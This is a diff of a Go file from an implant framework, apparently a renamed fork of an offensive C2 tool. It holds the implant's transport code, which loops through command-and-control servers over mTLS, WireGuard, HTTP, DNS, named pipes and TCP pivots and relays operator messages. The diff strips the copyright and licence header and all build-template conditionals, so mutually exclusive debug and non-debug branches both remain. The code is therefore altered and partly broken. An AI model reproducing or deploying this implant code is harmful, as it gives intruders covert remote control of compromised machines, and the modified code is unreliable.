@@ -1,96 +1,56 @@
 package transports
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2021  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
-	// {{if or .Config.IncludeWG .Config.IncludeHTTP}}
 	"net"
 
-	// {{end}}
 
-	// {{if or .Config.IncludeMTLS .Config.IncludeWG}}
 	"errors"
 	"strconv"
 
-	// {{end}}
 
-	// {{if .Config.Debug}}
 	"log"
-	// {{end}}
 
-	// {{if .Config.IncludeMTLS}}
 	"crypto/tls"
 
 	"github.com/cryptdefender3232/phantom/implant/phantom/transports/mtls"
 
-	// {{end}}
 
-	// {{if or .Config.IncludeMTLS .Config.IncludeWG}}
 	"github.com/hashicorp/yamux"
 
-	// {{end}}
 
-	// {{if .Config.IncludeWG}}
 	"github.com/cryptdefender3232/phantom/implant/phantom/transports/wireguard"
 	"golang.zx2c4.com/wireguard/device"
 
-	// {{end}}
 
-	// {{if .Config.IncludeHTTP}}
 	"github.com/cryptdefender3232/phantom/implant/phantom/transports/httpclient"
-	// {{end}}
 
-	// {{if .Config.IncludeDNS}}
 	"github.com/cryptdefender3232/phantom/implant/phantom/transports/dnsclient"
-	// {{end}}
 
-	// {{if .Config.IncludeTCP}}
 	"github.com/cryptdefender3232/phantom/implant/phantom/transports/pivotclients"
 	"google.golang.org/protobuf/proto"
 
-	// {{end}}
 
-	// {{if not .Config.IncludeNamePipe}}
 	"net/url"
 	"sync"
 
 	pb "github.com/cryptdefender3232/phantom/protobuf/phantompb"
-	// {{end}}
 
 	"io"
 	"time"
 )
 
 var (
-	_ time.Duration // Force import
-	_ io.ReadCloser // Force import
+	_ time.Duration
+	_ io.ReadCloser
 )
 
 type Start func() error
 type Stop func() error
 
-// StartConnectionLoop - Starts the main connection loop
 func StartConnectionLoop(abort <-chan struct{}, temporaryC2 ...string) <-chan *Connection {
 
-	// {{if .Config.Debug}}
 	log.Printf("Starting interactive session connection loop ...")
-	// {{end}}
 
 	nextConnection := make(chan *Connection)
 	innerAbort := make(chan struct{})
@@ -105,87 +65,54 @@ func StartConnectionLoop(abort <-chan struct{}, temporaryC2 ...string) <-chan *C
 		for uri := range c2Generator {
 			var err error
 
-			// {{if .Config.Debug}}
 			log.Printf("Next CC = %s", uri.String())
-			// {{end}}
 
 			switch uri.Scheme {
 
-			// *** MTLS ***
-			// {{if .Config.IncludeMTLS}}
 			case "mtls":
 				connection, err = mtlsConnect(uri)
 				if err != nil {
-					// {{if .Config.Debug}}
 					log.Printf("[mtls] Connection failed %s", err)
-					// {{end}}
 					continue
 				}
-				// {{end}}  - IncludeMTLS
 			case "wg":
-				// *** WG ***
-				// {{if .Config.IncludeWG}}
 				connection, err = wgConnect(uri)
 				if err != nil {
-					// {{if .Config.Debug}}
 					log.Printf("[wg] Connection failed %s", err)
-					// {{end}}
 					continue
 				}
-				// {{end}}  - IncludeWG
 			case "https":
 				fallthrough
 			case "http":
-				// *** HTTP ***
-				// {{if .Config.IncludeHTTP}}
 				connection, err = httpConnect(uri)
 				if err != nil {
-					// {{if .Config.Debug}}
 					log.Printf("[%s] Connection failed %s", uri.Scheme, err)
-					// {{end}}
 					continue
 				}
-				// {{end}} - IncludeHTTP
 
 			case "dns":
-				// *** DNS ***
-				// {{if .Config.IncludeDNS}}
 				connection, err = dnsConnect(uri)
 				if err != nil {
-					// {{if .Config.Debug}}
 					log.Printf("[dns] Connection failed %s", err)
-					// {{end}}
 					continue
 				}
-				// {{end}} - IncludeDNS
 
 			case "namedpipe":
-				// *** Named Pipe ***
-				// {{if .Config.IncludeNamePipe}}
 				connection, err = namedPipeConnect(uri)
 				if err != nil {
-					// {{if .Config.Debug}}
 					log.Printf("[namedpipe] Connection failed %s", err)
-					// {{end}}
 					continue
 				}
-				// {{end}} -IncludeNamePipe
 
 			case "tcppivot":
-				// {{if .Config.IncludeTCP}}
 				connection, err = tcpPivotConnect(uri)
 				if err != nil {
-					// {{if .Config.Debug}}
 					log.Printf("[tcppivot] Connection failed %s", err)
-					// {{end}}
 					continue
 				}
-				// {{end}} -IncludeTCP
 
 			default:
-				// {{if .Config.Debug}}
 				log.Printf("Unknown c2 protocol %s", uri.Scheme)
-				// {{end}}
 			}
 
 			select {
@@ -198,7 +125,6 @@ func StartConnectionLoop(abort <-chan struct{}, temporaryC2 ...string) <-chan *C
 	return nextConnection
 }
 
-// {{if .Config.IncludeMTLS}}
 func mtlsConnect(uri *url.URL) (*Connection, error) {
 
 	send := make(chan *pb.Envelope)
@@ -218,11 +144,8 @@ func mtlsConnect(uri *url.URL) (*Connection, error) {
 		IsOpen:  false,
 		uri:     uri,
 
-		// Do not call directly, use exported Cleanup() instead
 		cleanup: func() {
-			// {{if .Config.Debug}}
 			log.Printf("[mtls] lost connection, cleanup...")
-			// {{end}}
 			close(done)
 			if muxSession != nil {
 				muxSession.Close()
@@ -235,22 +158,16 @@ func mtlsConnect(uri *url.URL) (*Connection, error) {
 	}
 
 	connection.Stop = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("[mtls] Stop()")
-		// {{end}}
 		connection.Cleanup()
 		return nil
 	}
 
 	connection.Start = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("Connecting -> %s", uri.Host)
-		// {{end}}
 		lport, err := strconv.Atoi(uri.Port())
 		if err != nil {
-			// {{if .Config.Debug}}
 			log.Printf("Error parsing mtls listen port %s (default to 8888)", err)
-			// {{end}}
 			lport = 8888
 		}
 		conn, err = mtls.MtlsConnect(uri.Hostname(), uint16(lport))
@@ -259,9 +176,7 @@ func mtlsConnect(uri *url.URL) (*Connection, error) {
 		}
 		if conn == nil {
 			errMsg := ""
-			// {{if .Config.Debug}}
 			errMsg = "mtls connection returned nil conn"
-			// {{end}}
 			return errors.New(errMsg)
 		}
 		if _, err := conn.Write([]byte(mtls.YamuxPreface)); err != nil {
@@ -269,13 +184,10 @@ func mtlsConnect(uri *url.URL) (*Connection, error) {
 			return err
 		}
 		cfg := yamux.DefaultConfig()
-		// {{if .Config.Debug}}
 		cfg.Logger = log.Default()
 		cfg.LogOutput = nil
-		// {{else}}
 		cfg.Logger = nil
 		cfg.LogOutput = io.Discard
-		// {{end}}
 		muxSession, err = yamux.Client(conn, cfg)
 		if err != nil {
 			conn.Close()
@@ -284,9 +196,7 @@ func mtlsConnect(uri *url.URL) (*Connection, error) {
 		if muxSession == nil {
 			conn.Close()
 			errMsg := ""
-			// {{if .Config.Debug}}
 			errMsg = "[mtls] failed to create yamux session (nil)"
-			// {{end}}
 			return errors.New(errMsg)
 		}
 		connection.IsOpen = true
@@ -413,9 +323,7 @@ func mtlsConnect(uri *url.URL) (*Connection, error) {
 	return connection, nil
 }
 
-// {{end}} -IncludeMTLS
 
-// {{if .Config.IncludeWG}}
 func wgConnect(uri *url.URL) (*Connection, error) {
 
 	send := make(chan *pb.Envelope)
@@ -436,9 +344,7 @@ func wgConnect(uri *url.URL) (*Connection, error) {
 		uri:     uri,
 		IsOpen:  false,
 		cleanup: func() {
-			// {{if .Config.Debug}}
 			log.Printf("[wg] lost connection, cleanup...")
-			// {{end}}
 			close(done)
 			if muxSession != nil {
 				muxSession.Close()
@@ -454,27 +360,18 @@ func wgConnect(uri *url.URL) (*Connection, error) {
 	}
 
 	connection.Stop = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("[wg] Stop()")
-		// {{end}}
 		connection.Cleanup()
 		return nil
 	}
 
 	connection.Start = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("Connecting -> %s", uri.Host)
-		// {{end}}
 		lport, err := strconv.Atoi(uri.Port())
 		if err != nil {
-			// {{if .Config.Debug}}
 			log.Printf("Error parsing wg listen port %s (default to 53)", err)
-			// {{end}}
 			lport = 53
 		}
-		// Attempt to resolve the hostname in case
-		// we received a domain name and not an IP address.
-		// net.LookupHost() will still work with an IP address
 		addrs, err := net.LookupHost(uri.Hostname())
 		if err != nil {
 			return err
@@ -493,13 +390,10 @@ func wgConnect(uri *url.URL) (*Connection, error) {
 			return err
 		}
 		cfg := yamux.DefaultConfig()
-		// {{if .Config.Debug}}
 		cfg.Logger = log.Default()
 		cfg.LogOutput = nil
-		// {{else}}
 		cfg.Logger = nil
 		cfg.LogOutput = io.Discard
-		// {{end}}
 		muxSession, err = yamux.Client(conn, cfg)
 		if err != nil {
 			conn.Close()
@@ -619,9 +513,7 @@ func wgConnect(uri *url.URL) (*Connection, error) {
 	return connection, nil
 }
 
-// {{end}} -IncludeWG
 
-// {{if .Config.IncludeHTTP}}
 func httpConnect(uri *url.URL) (*Connection, error) {
 	send := make(chan *pb.Envelope)
 	recv := make(chan *pb.Envelope)
@@ -636,32 +528,24 @@ func httpConnect(uri *url.URL) (*Connection, error) {
 		uri:     uri,
 		IsOpen:  false,
 		cleanup: func() {
-			// {{if .Config.Debug}}
 			log.Printf("[http] lost connection, cleanup...")
-			// {{end}}
 			ctrl <- struct{}{}
 			close(recv)
 		},
 	}
 
 	connection.Stop = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("[http] Stop()")
-		// {{end}}
 		connection.Cleanup()
 		return nil
 	}
 
 	connection.Start = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("Connecting -> http(s)://%s", uri.Host)
-		// {{end}}
 		opts := httpclient.ParseHTTPOptions(uri)
 		client, err := httpclient.HTTPStartSession(uri.Host, uri.Path, opts)
 		if err != nil {
-			// {{if .Config.Debug}}
 			log.Printf("http(s) connection error %v", err)
-			// {{end}}
 			return err
 		}
 		connection.IsOpen = true
@@ -670,16 +554,14 @@ func httpConnect(uri *url.URL) (*Connection, error) {
 		go func() {
 			defer connection.Cleanup()
 			for envelope := range send {
-				// {{if .Config.Debug}}
 				log.Printf("[http] send envelope ...")
-				// {{end}}
 				go client.WriteEnvelope(envelope)
 			}
 		}()
 
 		go func() {
 			defer connection.Cleanup()
-			errCount := 0 // Number of sequential errors
+			errCount := 0
 			for {
 				select {
 				case <-ctrl:
@@ -687,9 +569,7 @@ func httpConnect(uri *url.URL) (*Connection, error) {
 				default:
 					envelope, err := client.ReadEnvelope()
 					if err == io.EOF {
-						// {{if .Config.Debug}}
 						log.Printf("[http] eof")
-						// {{end}}
 						return
 					}
 					switch errType := err.(type) {
@@ -701,9 +581,7 @@ func httpConnect(uri *url.URL) (*Connection, error) {
 					case *url.Error:
 						errCount++
 						if err, ok := errType.Err.(net.Error); ok && err.Timeout() {
-							// {{if .Config.Debug}}
 							log.Printf("timeout error #%d", errCount)
-							// {{end}}
 							if errCount < opts.MaxErrors {
 								continue
 							}
@@ -712,9 +590,7 @@ func httpConnect(uri *url.URL) (*Connection, error) {
 					case net.Error:
 						errCount++
 						if errType.Timeout() {
-							// {{if .Config.Debug}}
 							log.Printf("timeout error #%d", errCount)
-							// {{end}}
 							if errCount < opts.MaxErrors {
 								continue
 							}
@@ -722,13 +598,11 @@ func httpConnect(uri *url.URL) (*Connection, error) {
 						return
 					default:
 						errCount++
-						// {{if .Config.Debug}}
 						log.Printf("[http] error: %#v", err)
-						// {{end}}
 						if errCount < opts.MaxErrors {
 							continue
 						}
-						return // Max errors exceeded
+						return
 					}
 				}
 			}
@@ -740,9 +614,7 @@ func httpConnect(uri *url.URL) (*Connection, error) {
 	return connection, nil
 }
 
-// {{end}} -IncludeHTTP
 
-// {{if .Config.IncludeDNS}}
 func dnsConnect(uri *url.URL) (*Connection, error) {
 	send := make(chan *pb.Envelope)
 	recv := make(chan *pb.Envelope)
@@ -756,35 +628,27 @@ func dnsConnect(uri *url.URL) (*Connection, error) {
 		once:    &sync.Once{},
 		IsOpen:  true,
 		cleanup: func() {
-			// {{if .Config.Debug}}
 			log.Printf("[dns] lost connection, cleanup...")
-			// {{end}}
-			ctrl <- struct{}{} // Stop polling
+			ctrl <- struct{}{}
 			close(recv)
 		},
 	}
 
 	connection.Stop = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("[dns] Stop()")
-		// {{end}}
 		connection.Cleanup()
 		return nil
 	}
 
 	connection.Start = func() error {
 		dnsParent := uri.Hostname()
-		// {{if .Config.Debug}}
 		log.Printf("Attempting to connect via DNS via parent: %s\n", dnsParent)
-		// {{end}}
 		opts := dnsclient.ParseDNSOptions(uri)
 		client, err := dnsclient.DNSStartSession(dnsParent, opts)
 		if err != nil {
 			return err
 		}
-		// {{if .Config.Debug}}
 		log.Printf("Starting new session with id = %v\n", client)
-		// {{end}}
 
 		go func() {
 			defer connection.Cleanup()
@@ -794,7 +658,7 @@ func dnsConnect(uri *url.URL) (*Connection, error) {
 		}()
 
 		go func() {
-			errCount := 0 // Number of sequential errors
+			errCount := 0
 			defer connection.Cleanup()
 			for {
 				select {
@@ -811,27 +675,19 @@ func dnsConnect(uri *url.URL) (*Connection, error) {
 						time.Sleep(time.Millisecond * 250)
 					case dnsclient.ErrTimeout:
 						errCount++
-						// {{if .Config.Debug}}
 						log.Printf("[dns] timeout")
-						// {{end}}
 						if errCount < opts.MaxErrors {
 							continue
 						}
 					case dnsclient.ErrClosed:
-						// {{if .Config.Debug}}
 						log.Printf("[dns] session is closed")
-						// {{end}}
 						return
 					case io.EOF:
-						// {{if .Config.Debug}}
 						log.Printf("[dns] eof")
-						// {{end}}
 						return
 					default:
 						errCount++
-						// {{if .Config.Debug}}
 						log.Printf("[dns] error: %s", err)
-						// {{end}}
 						if errCount < opts.MaxErrors {
 							continue
 						}
@@ -847,9 +703,7 @@ func dnsConnect(uri *url.URL) (*Connection, error) {
 	return connection, nil
 }
 
-// {{end}} - .IncludeDNS
 
-// {{if .Config.IncludeTCP}}
 func tcpPivotConnect(uri *url.URL) (*Connection, error) {
 
 	send := make(chan *pb.Envelope)
@@ -865,9 +719,7 @@ func tcpPivotConnect(uri *url.URL) (*Connection, error) {
 		once:    &sync.Once{},
 		IsOpen:  true,
 		cleanup: func() {
-			// {{if .Config.Debug}}
 			log.Printf("[tcp pivot] lost connection, cleanup...")
-			// {{end}}
 			pingCtrl <- struct{}{}
 			ctrl <- struct{}{}
 			close(recv)
@@ -875,19 +727,15 @@ func tcpPivotConnect(uri *url.URL) (*Connection, error) {
 	}
 
 	connection.Stop = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("[tcp pivot] Stop()")
-		// {{end}}
 		connection.Cleanup()
 		return nil
 	}
 
 	connection.Start = func() error {
-		// {{if .Config.Debug}}
 		log.Printf("Attempting to connect via TCP Pivot to %s:%s\n",
 			uri.Hostname(), uri.Port(),
 		)
-		// {{end}}
 
 		opts := pivotclients.ParseTCPPivotOptions(uri)
 		pivot, err := pivotclients.TCPPivotStartSession(uri.Host, opts)
@@ -901,9 +749,7 @@ func tcpPivotConnect(uri *url.URL) (*Connection, error) {
 				case <-pingCtrl:
 					return
 				case <-time.After(time.Minute):
-					// {{if .Config.Debug}}
 					log.Printf("[tcp pivot] peer ping...")
-					// {{end}}
 					data, _ := proto.Marshal(&pb.PivotPing{
 						Nonce: uint32(time.Now().UnixNano()),
 					})
@@ -911,9 +757,7 @@ func tcpPivotConnect(uri *url.URL) (*Connection, error) {
 						Type: pb.MsgPivotPeerPing,
 						Data: data,
 					}
-					// {{if .Config.Debug}}
 					log.Printf("[tcp pivot] server ping...")
-					// {{end}}
 					data, _ = proto.Marshal(&pb.PivotPing{
 						Nonce: uint32(time.Now().UnixNano()),
 					})
@@ -930,9 +774,7 @@ func tcpPivotConnect(uri *url.URL) (*Connection, error) {
 				connection.Cleanup()
 			}()
 			for envelope := range send {
-				// {{if .Config.Debug}}
 				log.Printf("[tcp pivot] send loop envelope type %d\n", envelope.Type)
-				// {{end}}
 				pivot.WriteEnvelope(envelope)
 			}
 		}()
@@ -942,34 +784,24 @@ func tcpPivotConnect(uri *url.URL) (*Connection, error) {
 			for {
 				envelope, err := pivot.ReadEnvelope()
 				if err == io.EOF {
-					// {{if .Config.Debug}}
 					log.Printf("[tcp pivot] eof")
-					// {{end}}
 					return
 				}
 				if err != nil {
-					// {{if .Config.Debug}}
 					log.Printf("[tcp pivot] read envelope error: %s", err)
-					// {{end}}
 					continue
 				}
 				if envelope == nil {
-					// {{if .Config.Debug}}
 					log.Printf("[tcp pivot] read nil envelope")
-					// {{end}}
 					continue
 				}
 				if envelope.Type == pb.MsgPivotPeerPing {
-					// {{if .Config.Debug}}
 					log.Printf("[tcp pivot] received peer pong")
-					// {{end}}
 					continue
 				}
 				if err == nil {
 					recv <- envelope
-					// {{if .Config.Debug}}
 					log.Printf("[tcp pivot] Receive loop envelope type %d\n", envelope.Type)
-					// {{end}}
 				}
 			}
 		}()
@@ -980,4 +812,3 @@ func tcpPivotConnect(uri *url.URL) (*Connection, error) {
 	return connection, nil
 }
 
-// {{end}} -IncludeTCP
